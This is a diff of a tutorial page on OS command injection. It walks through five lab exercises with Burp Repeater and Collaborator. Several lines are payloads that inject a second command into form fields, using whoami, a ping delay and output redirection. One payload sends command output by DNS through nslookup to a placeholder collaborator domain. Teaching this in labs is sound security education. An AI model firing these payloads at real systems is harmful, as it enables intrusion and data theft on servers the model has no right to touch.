@@ -4,61 +4,124 @@
 
 > **In plain words:** Input from a web page is run as a command on the server.
 
-**On this page:** [What it is](#what-it-is) · [Basic example](#basic-example) · [Blind command injection](#blind-command-injection) · [Command separators](#command-separators) · [Mitigation](#mitigation)
+You ask the website to check the stock. Behind the scenes it types a command on its own computer. So what if you add a second command to your question? The computer just does as it's told.
+
+**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [Labs](#labs) · [Command separators](#command-separators) · [Mitigation](#mitigation)
+
+<details>
+<summary><b>Jump to a lab (5)</b></summary>
+
+1. [Simple command injection](#lab-simple-command-injection)
+2. [Blind injection with a time delay](#lab-blind-injection-with-a-time-delay)
+3. [Blind injection with output redirection](#lab-blind-injection-with-output-redirection)
+4. [Blind injection with an external server](#lab-blind-injection-with-an-external-server)
+5. [Blind injection with data theft](#lab-blind-injection-with-data-theft)
+
+</details>
 
 ## What it is
 
 The app passes user input to the operating system without proper checks. An attacker can then run commands and may take over the application and its data.
 
-## Basic example
+## Impact
 
-1. Open a product and click **Check stock**.
-2. Find the `storeId` parameter in Burp.
-3. Add `| whoami` after it.
-4. The reply shows the current system user.
+- The attacker runs commands on the server.
+- All application data can be read or changed.
+- The server becomes a doorway to other internal systems.
+- Malware can be installed.
 
-## Blind command injection
+## Labs
 
-The command runs, but its output is not shown.
+### Lab: Simple command injection
 
-### Detect it with a delay
+**Goal:** Find out which user the server runs as.
 
-1. Intercept the **Submit feedback** request.
-2. Test each field in turn. In this lab, `email` is vulnerable.
-3. Add a ping that takes about 10 seconds:
+**Method:** The `|` symbol passes control to a second command.
+
+**Steps**
+
+1. Open a product, click **Check stock** and send the request to Repeater.
+2. Find `storeId` and change it to:
 
 ```text
-email=x||ping -c 10 127.0.0.1||
+storeId=1|whoami
 ```
 
-4. A slow reply confirms the command ran.
+3. The reply contains the user name.
 
-### Save the output to a file
+### Lab: Blind injection with a time delay
 
-1. Change the `email` value:
+**Goal:** Prove that a command ran when nothing is shown.
+
+**Method:** `ping` with a count takes a known time. A slow reply is your proof.
+
+**Steps**
+
+1. Send the **Submit feedback** request to Repeater.
+2. Test each field: name, email, subject and message. Here, `email` is the weak one.
+3. Use:
+
+```text
+email=x||ping+-c+10+127.0.0.1||
+```
+
+4. The reply takes about 10 seconds.
+
+### Lab: Blind injection with output redirection
+
+**Goal:** Read the result of `whoami`.
+
+**Method:** Save the output in a folder that the website serves, then open the file.
+
+**Steps**
+
+1. Change `email` in the feedback request:
 
 ```text
 email=||whoami>/var/www/images/output.txt||
 ```
 
-2. Open any product image and find its request in Burp.
-3. Change the image file name to `output.txt`.
-4. The reply contains the result of `whoami`.
-
-### Use an external server (OAST)
-
-1. Send a lookup to Burp Collaborator:
+2. Open any product image and send its request to Repeater.
+3. Change the file name to `output.txt`:
 
 ```text
-email=x||nslookup x.YOUR-COLLABORATOR||
+GET /image?filename=output.txt
 ```
 
-2. A DNS request in Collaborator confirms the command ran.
-3. To see output, place a command inside the domain name:
+4. The reply contains the user name.
+
+### Lab: Blind injection with an external server
+
+**Goal:** Make the server contact you.
+
+**Method:** `nslookup` asks for your domain name, and Collaborator records it.
+
+**Steps**
+
+1. Change `email`:
 
 ```text
-email=x||nslookup `whoami`.YOUR-COLLABORATOR||
+email=x||nslookup+x.YOUR-COLLABORATOR||
 ```
+
+2. Open **Collaborator** and poll. A DNS lookup proves that the command ran.
+
+### Lab: Blind injection with data theft
+
+**Goal:** Receive the output of a command.
+
+**Method:** Backticks run a command first and place its result in the domain name.
+
+**Steps**
+
+1. Change `email`:
+
+```text
+email=||nslookup+`whoami`.YOUR-COLLABORATOR||
+```
+
+2. Poll **Collaborator**. The user name is the first part of the domain name.
+3. Submit it.
 
 ## Command separators
 
